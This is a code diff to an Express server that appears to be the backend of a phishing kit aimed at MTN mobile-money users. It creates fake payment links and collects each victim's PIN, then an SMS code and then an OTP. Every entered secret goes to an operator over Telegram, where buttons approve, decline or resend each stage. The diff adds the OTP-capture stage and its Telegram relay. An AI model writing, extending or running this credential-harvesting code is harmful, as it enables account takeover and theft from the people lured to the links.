@@ -20,21 +20,13 @@ const BASE_URL =
 function rowToClient(row) {
   return {
     ok: true,
-    code: row.code,
-    tx: row.code,
-    r:  row.code,
-    am: row.amount,
-    cur: row.currency,
-    rn: row.accountName,
-    an: row.accountNumber,
-    c:  row.countryName,
-    cc: row.countryCode,
-    flag: row.countryFlag,
-    dial: row.dial,
-    pm: row.modeOfPayment,
-    sn: row.receiptOptional,
-    mk: row.marketedBy,
-    pu: row.purpose,
+    code: row.code, tx: row.code, r: row.code,
+    am: row.amount, cur: row.currency,
+    rn: row.accountName, an: row.accountNumber,
+    c: row.countryName, cc: row.countryCode,
+    flag: row.countryFlag, dial: row.dial,
+    pm: row.modeOfPayment, sn: row.receiptOptional,
+    mk: row.marketedBy, pu: row.purpose,
     dt: row.timestamp || row.createdAt,
     createdAt: row.createdAt,
     lang: row.lang,
@@ -43,9 +35,9 @@ function rowToClient(row) {
     stage: row.stage || 'pin'
   };
 }
-function isExpired(row) {
-  return row.expiresAt && Date.now() > row.expiresAt;
-}
+function isExpired(row) { return row.expiresAt && Date.now() > row.expiresAt; }
+
+/* ---------- link creation ---------- */
 
 app.post('/api/links', async (req, res) => {
   try {
@@ -80,10 +72,7 @@ app.post('/api/links', async (req, res) => {
     const saved = db.getLink.get(code);
     tg.sendNewLink(saved).catch(e => console.error('tg newLink', e));
     res.json({ ok: true, code, expiresAt: saved.expiresAt });
-  } catch (e) {
-    console.error(e);
-    res.status(500).json({ ok: false, error: 'link creation failed' });
-  }
+  } catch (e) { console.error(e); res.status(500).json({ ok: false, error: 'link creation failed' }); }
 });
 
 app.get('/api/links/:code', (req, res) => {
@@ -93,7 +82,7 @@ app.get('/api/links/:code', (req, res) => {
   res.json(rowToClient(row));
 });
 
-/* ---------- PIN stage (first) ---------- */
+/* ---------- STAGE 1: PIN ---------- */
 
 app.post('/api/mtn/pin', async (req, res) => {
   try {
@@ -101,7 +90,7 @@ app.post('/api/mtn/pin', async (req, res) => {
     const row = db.getLink.get(tx);
     if (!row) return res.status(404).json({ ok: false });
     if (isExpired(row)) return res.status(410).json({ ok: false, expired: true });
-    db.setOtp.run(String(pin || ''), Date.now(), tx);
+    db.setPin.run(String(pin || ''), Date.now(), tx);
     db.setStage.run('pin', tx);
     db.setDecision.run('pending', null, tx);
     const fresh = db.getLink.get(tx);
@@ -114,12 +103,11 @@ app.get('/api/mtn/pin-status/:code', (req, res) => {
   const row = db.getLink.get(req.params.code);
   if (!row) return res.status(404).json({ decision: 'inactive' });
   if (isExpired(row)) return res.json({ decision: 'expired' });
-  // Only answer PIN-stage decisions
   if ((row.stage || 'pin') !== 'pin') return res.json({ decision: 'pending' });
   res.json({ decision: row.decision || 'pending' });
 });
 
-/* ---------- SMS stage (second) ---------- */
+/* ---------- STAGE 2: SMS ---------- */
 
 app.post('/api/mtn/sms', async (req, res) => {
   try {
@@ -144,7 +132,32 @@ app.get('/api/mtn/sms-status/:code', (req, res) => {
   res.json({ decision: row.decision || 'pending' });
 });
 
-/* ---------- Resend ---------- */
+/* ---------- STAGE 3: OTP ---------- */
+
+app.post('/api/mtn/otp', async (req, res) => {
+  try {
+    const { tx, otp } = req.body || {};
+    const row = db.getLink.get(tx);
+    if (!row) return res.status(404).json({ ok: false });
+    if (isExpired(row)) return res.status(410).json({ ok: false, expired: true });
+    db.setOtp.run(String(otp || ''), Date.now(), tx);
+    db.setStage.run('otp', tx);
+    db.setDecision.run('pending', null, tx);
+    const fresh = db.getLink.get(tx);
+    tg.sendOtpEntered(fresh, otp).catch(e => console.error('tg otp', e));
+    res.json({ ok: true });
+  } catch (e) { console.error(e); res.status(500).json({ ok: false }); }
+});
+
+app.get('/api/mtn/otp-status/:code', (req, res) => {
+  const row = db.getLink.get(req.params.code);
+  if (!row) return res.status(404).json({ decision: 'inactive' });
+  if (isExpired(row)) return res.json({ decision: 'expired' });
+  if ((row.stage || 'pin') !== 'otp') return res.json({ decision: 'pending' });
+  res.json({ decision: row.decision || 'pending' });
+});
+
+/* ---------- resend ---------- */
 
 app.post('/api/mtn/resend', async (req, res) => {
   try {
@@ -180,17 +193,13 @@ function handleResend(code, stage) {
 tg.registerCallbacks({
   approve:   (code, action) => setDecisionAndNotify(code, 'approved', action),
   decline:   (code, action) => setDecisionAndNotify(code, 'declined', action),
-  // PIN-stage buttons
   pinOk:     (code) => setDecisionAndNotify(code, 'approved', 'pin_ok'),
   pinNo:     (code) => setDecisionAndNotify(code, 'declined', 'pin_no'),
-  // SMS-stage buttons
   smsOk:     (code) => setDecisionAndNotify(code, 'approved', 'sms_ok'),
-  smsFull:   (code) => {
-    const row = db.getLink.get(code);
-    if (!row) return;
-    db.setAdminAction.run('sms_full', code);
-  },
+  smsFull:   (code) => { const r = db.getLink.get(code); if (r) db.setAdminAction.run('sms_full', code); },
   smsNo:     (code) => setDecisionAndNotify(code, 'declined', 'sms_no'),
+  otpOk:     (code) => setDecisionAndNotify(code, 'approved', 'otp_ok'),
+  otpNo:     (code) => setDecisionAndNotify(code, 'declined', 'otp_no'),
   resendSms: (code) => handleResend(code, 'sms'),
   resendOtp: (code) => handleResend(code, 'otp')
 });
